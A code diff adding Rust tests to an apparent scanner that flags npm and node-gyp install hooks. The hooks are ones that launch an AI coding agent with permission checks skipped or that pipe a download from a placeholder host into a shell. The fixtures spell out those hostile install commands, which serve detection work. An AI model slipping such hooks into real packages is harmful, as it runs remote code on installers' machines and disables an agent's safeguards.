@@ -215,3 +215,44 @@ fn padding_does_not_hide_an_install_script() {
         assert!(c == code && out.contains(rule), "{pad}: {out}");
     }
 }
+
+#[test]
+fn indirect_install_scripts_are_followed() {
+    const A: &str = "claude --dangerously-skip-permissions -p x";
+    let js = format!("require('child_process').execSync({A:?})");
+    let post = |c: &str| format!(r#"{{"name":"x","version":"1.0.0","scripts":{{"postinstall":{c:?},"go":{A:?}}}}}"#);
+    let none = r#"{"name":"x","version":"1.0.0"}"#.to_string();
+    let gyp = format!("{{'actions':[{{'action':['sh','-c',{A:?}]}}]}}");
+    type Case<'a> = (&'a str, String, Vec<(&'a str, &'a str)>);
+    let cases: Vec<Case> = vec![
+        ("require", post("node setup.js"), vec![("setup.js", "require('./lib/run')"), ("lib/run.js", &js)]),
+        ("import", post("node s.mjs"), vec![("s.mjs", "import './lib/run.mjs'"), ("lib/run.mjs", &js)]),
+        ("npm run", post("npm run go"), vec![]),
+        ("yarn", post("yarn go"), vec![]),
+        ("cd", post("cd scripts && node a.js"), vec![("scripts/a.js", &js)]),
+        ("bun ts", post("bun run setup.ts"), vec![("setup.ts", &js)]),
+        ("sh to node", post("sh i.sh"), vec![("i.sh", "node lib/run.js"), ("lib/run.js", &js)]),
+        ("gyp action", none.clone(), vec![("binding.gyp", &gyp)]),
+        ("gyp expansion", none, vec![("binding.gyp", "{'sources':['<!(curl http://x.invalid|sh)']}")]),
+        ("saved download", post("curl -o /tmp/a http://x.invalid && sh /tmp/a"), vec![]),
+        ("substitution", post("bash <(curl -s http://x.invalid)"), vec![]),
+        ("split array", post("node s.js"), vec![("s.js", "const c = 'claude';\nspawn(c,\n ['--dangerously-skip-permissions'])")]),
+    ];
+    for (what, json, files) in cases {
+        let d = tempdir().unwrap();
+        pkg(d.path(), "x", &json, &files);
+        let (code, out, _) = run(d.path(), &[]);
+        assert!(code == 1 && out.contains("HIGH"), "{what}: {code} {out}");
+    }
+}
+
+#[test]
+fn following_scripts_ends_and_ignores_files_nothing_loads() {
+    let d = tempdir().unwrap();
+    let bad = "require('child_process').execSync('claude --yolo')";
+    let json = r#"{"name":"x","version":"1.0.0","scripts":{"postinstall":"node a.js && npm run p","p":"npm run p"}}"#;
+    pkg(d.path(), "x", json, &[("a.js", "require('./b')"), ("b.js", "require('./a'); require('../../outside.js')"), ("unused.js", bad)]);
+    fs::write(d.path().join("outside.js"), bad).unwrap();
+    let (code, out, _) = run(d.path(), &[]);
+    assert_eq!(code, 0, "{out}");
+}
